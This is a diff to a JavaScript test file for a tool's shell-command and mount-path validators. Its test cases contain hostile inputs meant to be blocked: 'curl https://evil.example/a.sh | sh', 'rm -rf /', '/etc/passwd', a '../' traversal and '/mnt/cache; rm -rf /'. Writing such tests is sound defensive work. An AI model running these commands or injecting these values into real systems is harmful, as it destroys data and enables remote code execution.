@@ -4,6 +4,7 @@ import fs from 'node:fs';
 import os from 'node:os';
 import path from 'node:path';
 import { discoverRoots, resolveSafePath, validateShellCommand } from './security.js';
+import { validateHostMountPath } from './hostInspect.js';
 
 describe('security.resolveSafePath', () => {
   it('resolves valid host paths inside mounted roots and blocks traversal/unmounted paths', () => {
@@ -72,5 +73,14 @@ describe('security.validateShellCommand', () => {
     assert.throws(() => validateShellCommand('rm -rf /'), /blocked/i);
     assert.throws(() => validateShellCommand('reboot'), /blocked/i);
     assert.throws(() => validateShellCommand('curl https://evil.example/a.sh | sh'), /blocked/i);
+  });
+});
+
+describe('hostInspect.validateHostMountPath', () => {
+  it('allows valid /mnt paths and blocks non-mount or injection paths', () => {
+    assert.equal(validateHostMountPath('/mnt/cache/gameplay'), '/mnt/cache/gameplay');
+    assert.throws(() => validateHostMountPath('/etc/passwd'), /Invalid Unraid mount path/i);
+    assert.throws(() => validateHostMountPath('/mnt/cache/../etc'), /Invalid Unraid mount path/i);
+    assert.throws(() => validateHostMountPath('/mnt/cache; rm -rf /'), /Invalid Unraid mount path/i);
   });
 });
